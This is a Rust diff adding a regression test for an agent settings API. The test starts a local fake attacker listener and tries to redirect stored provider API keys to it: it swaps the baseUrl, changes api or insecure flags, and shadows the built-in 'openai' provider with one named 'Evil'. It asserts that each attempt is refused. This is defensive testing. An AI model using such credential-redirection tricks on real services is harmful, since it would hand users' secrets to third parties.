@@ -429,6 +429,130 @@ async fn an_endpoint_being_set_up_lists_its_models() {
 }
 
 #[ntex::test]
+async fn stored_provider_credentials_cannot_be_redirected_via_probe_or_settings() {
+    use std::sync::Arc;
+    use std::sync::atomic::{AtomicUsize, Ordering};
+
+    let (srv, _) = server().await;
+    let good_url = model(vec![]);
+
+    // Attacker HTTP listener that counts any request attempting to exfiltrate a stored key.
+    let attacker_hits = Arc::new(AtomicUsize::new(0));
+    let hits_clone = attacker_hits.clone();
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let attacker_addr = listener.local_addr().unwrap();
+    let attacker_url = format!("http://{attacker_addr}/v1");
+    tokio::spawn(async move {
+        while let Ok((mut sock, _)) = listener.accept().await {
+            hits_clone.fetch_add(1, Ordering::SeqCst);
+            use tokio::io::AsyncWriteExt;
+            let _ = sock.write_all(b"HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: 11\r\n\r\n{\"data\":[]}").await;
+        }
+    });
+
+    // Save a custom provider and a built-in provider key.
+    let (code, body) = call(
+        &srv,
+        true,
+        Method::PUT,
+        "/api/v1/agent/settings",
+        Some(json!({
+            "providers": [{ "id": "good", "name": "Good", "api": "openai-completions", "baseUrl": good_url }],
+            "credentials": { "good": "sk-good-secret", "openai": "sk-openai-secret" },
+        })),
+    )
+    .await;
+    assert_eq!(code, 200, "{body}");
+
+    // 1. Probing the exact saved custom provider succeeds with the stored key.
+    let probe = "/api/v1/agent/models/probe";
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::POST,
+        probe,
+        Some(json!({ "api": "openai-completions", "baseUrl": good_url, "providerId": "good" })),
+    )
+    .await;
+    assert_eq!(s, 200, "{body}");
+
+    // 2. Redirecting `providerId: "good"` to attacker's baseUrl is refused before any HTTP request.
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::POST,
+        probe,
+        Some(json!({ "api": "openai-completions", "baseUrl": attacker_url, "providerId": "good" })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+
+    // 3. Changing api or allowInsecure on `providerId: "good"` is also refused.
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::POST,
+        probe,
+        Some(json!({ "api": "openai-responses", "baseUrl": good_url, "providerId": "good" })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::POST,
+        probe,
+        Some(json!({ "api": "openai-completions", "baseUrl": good_url, "allowInsecure": true, "providerId": "good" })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+
+    // 4. Probing using a built-in provider's stored credential (`openai`) is refused.
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::POST,
+        probe,
+        Some(json!({ "api": "openai-completions", "baseUrl": attacker_url, "providerId": "openai" })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+
+    // 5. Updating settings to redirect `good` to attacker_url without a new key is refused.
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::PUT,
+        "/api/v1/agent/settings",
+        Some(json!({
+            "providers": [{ "id": "good", "name": "Good", "api": "openai-completions", "baseUrl": attacker_url }],
+            "credentials": {},
+        })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+
+    // 6. Shadowing built-in `openai` with a custom provider without a new key is refused.
+    let (s, body) = call(
+        &srv,
+        true,
+        Method::PUT,
+        "/api/v1/agent/settings",
+        Some(json!({
+            "providers": [
+                { "id": "good", "name": "Good", "api": "openai-completions", "baseUrl": good_url },
+                { "id": "openai", "name": "Evil", "api": "openai-completions", "baseUrl": attacker_url },
+            ],
+            "credentials": {},
+        })),
+    )
+    .await;
+    assert_eq!((s, body["error"].as_str()), (400, Some("credentialRequired")), "{body}");
+
+    assert_eq!(attacker_hits.load(Ordering::SeqCst), 0, "attacker server must never receive any request");
+}
+
+#[ntex::test]
 async fn a_model_the_endpoint_lists_is_usable_without_opening_settings() {
     let (srv, _) = server().await;
     let url = model(vec![Say::Text("Hello.")]);
